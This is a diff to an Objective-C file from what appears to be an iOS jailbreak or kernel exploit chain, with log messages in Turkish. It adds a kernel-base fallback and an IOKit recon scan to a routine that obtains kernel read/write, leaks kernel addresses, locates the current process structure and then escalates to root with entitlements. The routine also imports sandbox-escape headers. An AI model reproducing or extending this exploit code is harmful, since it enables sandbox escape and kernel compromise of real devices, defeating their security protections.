@@ -5,6 +5,7 @@
 
 #import "sandbox_escape.h"
 #import "kernel_rw.h"
+#import "IOKitRecon.h"
 #import "RootCheck.h"
 #import "EntitlementManager.h"
 #import "PanicPrevention.h"
@@ -58,15 +59,17 @@ static NSString *const kDefaultEntitlementsPlist =
 }
 
 - (uint64_t)resolveCurrentProcAddress:(CoreLogCallback)logCallback {
-    uint64_t agxVa = krw_get_agx_va();
-    if (agxVa == 0) {
-        [self emitLog:logCallback format:@"UYARI: krw_get_agx_va() 0 döndü."];
+    uint64_t kvaBase = krw_get_kernel_base();
+    if (kvaBase == 0) {
+        kvaBase = krw_get_agx_va();
+    }
+    if (kvaBase == 0) {
+        [self emitLog:logCallback format:@"UYARI: Geçerli KVA tabanı 0 döndü."];
         return 0;
     }
 
-    // Eğer adres hala GPU sanal alanında (0x150000000 gibi) kaldıysa KVA sızıntısı oluşmamıştır
-    if ((agxVa & 0xFFFFFF0000000000ULL) != 0xFFFFFF0000000000ULL) {
-        [self emitLog:logCallback format:@"UYARI: AGX yalnızca GPUVA (0x%llx) eşledi; KVA sızıntısı yakalanamadı (iOS 27.2 IOSurface OOB yamalı).", agxVa];
+    if ((kvaBase & 0xFFFFFF0000000000ULL) != 0xFFFFFF0000000000ULL) {
+        [self emitLog:logCallback format:@"UYARI: Yalnızca GPUVA (0x%llx) eşlendi; KVA sızıntısı yakalanamadı.", kvaBase];
         return 0;
     }
 
@@ -87,7 +90,7 @@ static NSString *const kDefaultEntitlementsPlist =
 
     for (size_t l = 0; l < sizeof(layouts) / sizeof(layouts[0]); l++) {
         for (uint64_t off = 0; off < scanWindow; off += 0x10ULL) {
-            uint64_t candidate = agxVa + off;
+            uint64_t candidate = kvaBase + off;
             uint32_t pidVal = kread32(candidate + layouts[l].pidOff);
             if ((pid_t)pidVal != myPid) continue;
 
@@ -123,15 +126,23 @@ static NSString *const kDefaultEntitlementsPlist =
 
     // --- FAZ 2.1: Kernel RW ---
     po_begin_timer("faz2_krw");
-    [self emitLog:logCallback format:@"[2/5] AGX/IOSurface Kernel R/W başlatılıyor..."];
+    [self emitLog:logCallback format:@"[2/5] Kernel R/W başlatılıyor..."];
     int krwRet = krw_init();
-    if (krwRet != 0) {
-        [self emitLog:logCallback format:@"HATA: krw_init başarısız (hata kodu=%d).", krwRet];
+    if (krwRet != KRW_SUCCESS) {
+        if (krwRet == KRW_ERR_NO_KVA_LEAK) {
+            [self emitLog:logCallback format:@"HATA: Yalnızca GPUVA eşlendi, KVA sızıntısı yakalanamadı (kod=%d).", krwRet];
+            [IOKitRecon runSurfaceScanWithCallback:^(NSString *line) {
+                [self emitLog:logCallback format:@"%@", line];
+            }];
+        } else {
+            [self emitLog:logCallback format:@"HATA: krw_init başarısız (hata kodu=%d).", krwRet];
+        }
         [self shutdownAndCleanup];
         return NO;
     }
     double t2 = po_end_timer_ms("faz2_krw");
-    [self emitLog:logCallback format:@"OK: KRW aktif (Taban VA=0x%llx, %.2f ms).", krw_get_agx_va(), t2];
+    uint64_t activeKva = krw_get_kernel_base() ? krw_get_kernel_base() : krw_get_agx_va();
+    [self emitLog:logCallback format:@"OK: KRW aktif (KVA Taban=0x%llx, %.2f ms).", activeKva, t2];
 
     // --- FAZ 2.2: Root Escalation & Entitlements ---
     po_begin_timer("faz2_root");
